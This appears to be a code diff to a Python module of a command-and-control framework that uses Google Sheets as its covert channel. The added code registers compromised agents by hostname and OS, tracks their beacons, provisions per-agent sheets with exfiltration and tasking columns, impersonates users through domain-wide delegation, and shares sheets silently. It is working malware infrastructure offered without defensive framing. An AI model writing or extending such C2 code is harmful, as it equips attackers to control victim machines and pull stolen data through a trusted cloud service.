@@ -5,30 +5,73 @@ import gspread
 from google.oauth2 import service_account
 from typing import Optional, List, Dict, Any
 
-from .config import SCOPES, MASTER_COLUMNS, EXFIL_COLUMNS, TASK_COLUMNS, HEARTBEAT_COLUMNS, AGENT_TABS
+from .config import SCOPES, MASTER_COLUMNS, EXFIL_COLUMNS, TASK_COLUMNS, HEARTBEAT_COLUMNS, AGENT_TABS, DELEGATED_USER_EMAIL
 from .utils import safe_sheet_access
 
 
 class SheetManager:
     """Base class for Google Sheets operations"""
 
-    def __init__(self, credentials_path: str):
-        """Initialize with service account credentials"""
+    def __init__(self, credentials_path: str, delegated_user: str = None):
+        """
+        Initialize with service account credentials
+
+        Args:
+            credentials_path: Path to service account JSON
+            delegated_user: Email to impersonate (for domain-wide delegation)
+                           If None, uses DELEGATED_USER_EMAIL from config
+        """
         self.credentials_path = credentials_path
+        self.delegated_user = delegated_user or DELEGATED_USER_EMAIL
         self.client = None
         self._connect()
 
     def _connect(self):
         """Establish connection to Google Sheets API"""
         try:
+            # Try OAuth user credentials first (if available)
+            from pathlib import Path
+            user_token_path = Path(__file__).parent.parent / 'keys' / 'user_token.pickle'
+
+            if user_token_path.exists():
+                print("[*] Using OAuth user credentials...")
+                import pickle
+                with open(user_token_path, 'rb') as token:
+                    creds = pickle.load(token)
+
+                # Refresh if needed
+                if creds.expired and creds.refresh_token:
+                    from google.auth.transport.requests import Request
+                    creds.refresh(Request())
+                    # Save refreshed token
+                    with open(user_token_path, 'wb') as token:
+                        pickle.dump(creds, token)
+
+                self.client = gspread.authorize(creds)
+                print(f"[+] Connected to Google Sheets API (OAuth user)")
+                return
+
+            # Fall back to service account
             creds = service_account.Credentials.from_service_account_file(
                 self.credentials_path,
                 scopes=SCOPES
             )
+
+            # Use domain-wide delegation if user email provided
+            if self.delegated_user:
+                creds = creds.with_subject(self.delegated_user)
+                print(f"[+] Connected to Google Sheets API (acting as {self.delegated_user})")
+            else:
+                print(f"[+] Connected to Google Sheets API (service account)")
+
             self.client = gspread.authorize(creds)
-            print(f"[+] Connected to Google Sheets API")
+
         except Exception as e:
             print(f"[!] Failed to connect to Google Sheets API: {e}")
+            if "subject claim" in str(e).lower() or "unauthorized_client" in str(e).lower():
+                print(f"[!] Domain-wide delegation may not be enabled")
+                print(f"[!] Run: python3 setup_oauth.py (for OAuth alternative)")
+                print(f"[!] See: docs/TROUBLESHOOTING.md for setup instructions")
             raise
 
     @safe_sheet_access
@@ -82,10 +125,19 @@ class SheetManager:
         worksheet.update_cell(row, col, value)
 
     @safe_sheet_access
-    def share_sheet(self, sheet_id: str, email: str, role: str = 'writer'):
-        """Share sheet with email address"""
+    def share_sheet(self, sheet_id: str, email: str, role: str = 'writer', notify: bool = False):
+        """
+        Share sheet with email address
+
+        Args:
+            sheet_id: Sheet to share
+            email: Email address (user or service account)
+            role: 'reader', 'writer', or 'owner'
+            notify: Send email notification (False for service accounts)
+        """
         sheet = self.get_sheet(sheet_id)
-        sheet.share(email, perm_type='user', role=role)
+        sheet.share(email, perm_type='user', role=role, notify=notify)
+        print(f"[+] Shared sheet {sheet_id[:8]}... with {email} ({role})")
 
 
 class MasterSheetManager(SheetManager):
@@ -113,15 +165,73 @@ class MasterSheetManager(SheetManager):
             print(f"[!] Error ensuring master sheet: {e}")
             raise
 
-    def register_agent(self, agent_id: str, sheet_id: str, hostname: str, os_info: str, timestamp: str, status: str = 'active'):
-        """Register new agent in master sheet"""
-        row_data = [agent_id, sheet_id, hostname, os_info, timestamp, timestamp, status]
+    def register_agent(self, agent_id: str, sa_email: str, sheet_id: Optional[str], hostname: str, os_info: str, first_seen: str, last_beacon: str, status: str = 'pending'):
+        """
+        Register new agent in master sheet
+
+        Args:
+            agent_id: Unique agent identifier
+            sa_email: Agent's service account email (for sheet sharing)
+            sheet_id: Agent's sheet ID (None if pending C2 assignment)
+            hostname: Agent hostname
+            os_info: Operating system info
+            first_seen: First registration timestamp
+            last_beacon: Last heartbeat timestamp
+            status: pending, registered, active, etc.
+        """
+        # New column order: Agent_ID, SA_Email, Sheet_ID, Hostname, OS, First_Seen, Last_Beacon, Status
+        row_data = [agent_id, sa_email, sheet_id or '', hostname, os_info, first_seen, last_beacon, status]
         self.append_row(self.master_sheet_id, 'Sheet1', row_data)
-        print(f"[+] Agent {agent_id} registered in master sheet")
+        print(f"[+] Agent {agent_id[:8]}... registered in master sheet (status: {status})")
 
     def get_all_agents(self) -> List[Dict[str, Any]]:
         """Get all registered agents"""
         return self.get_all_records(self.master_sheet_id, 'Sheet1')
+
+    def get_agent_sheet_id(self, agent_id: str) -> Optional[str]:
+        """
+        Get assigned sheet ID for an agent
+
+        Args:
+            agent_id: Agent identifier
+
+        Returns:
+            Sheet ID if assigned, None if still pending
+        """
+        records = self.get_all_agents()
+        for record in records:
+            if record.get('Agent_ID') == agent_id:
+                sheet_id = record.get('Sheet_ID', '').strip()
+                return sheet_id if sheet_id else None
+        return None
+
+    def get_pending_registrations(self) -> List[Dict[str, Any]]:
+        """
+        Get all agents with status='pending' (waiting for C2 to assign sheets)
+
+        Returns:
+            List of agent records that need sheet provisioning
+        """
+        records = self.get_all_agents()
+        return [r for r in records if r.get('Status') == 'pending']
+
+    def update_agent_sheet_id(self, agent_id: str, sheet_id: str, status: str = 'registered'):
+        """
+        Update agent's sheet_id and status (called by C2 after provisioning)
+
+        Args:
+            agent_id: Agent identifier
+            sheet_id: Newly created sheet ID
+            status: New status (default: 'registered')
+        """
+        records = self.get_all_agents()
+        for idx, record in enumerate(records, start=2):  # Start at 2 (1 is header)
+            if record.get('Agent_ID') == agent_id:
+                # Column 3 = Sheet_ID, Column 8 = Status
+                self.update_cell(self.master_sheet_id, 'Sheet1', idx, 3, sheet_id)
+                self.update_cell(self.master_sheet_id, 'Sheet1', idx, 8, status)
+                print(f"[+] Updated agent {agent_id[:8]}... with sheet {sheet_id[:8]}... (status: {status})")
+                break
 
     def update_agent_beacon(self, agent_id: str, timestamp: str):
         """Update last beacon time for an agent"""
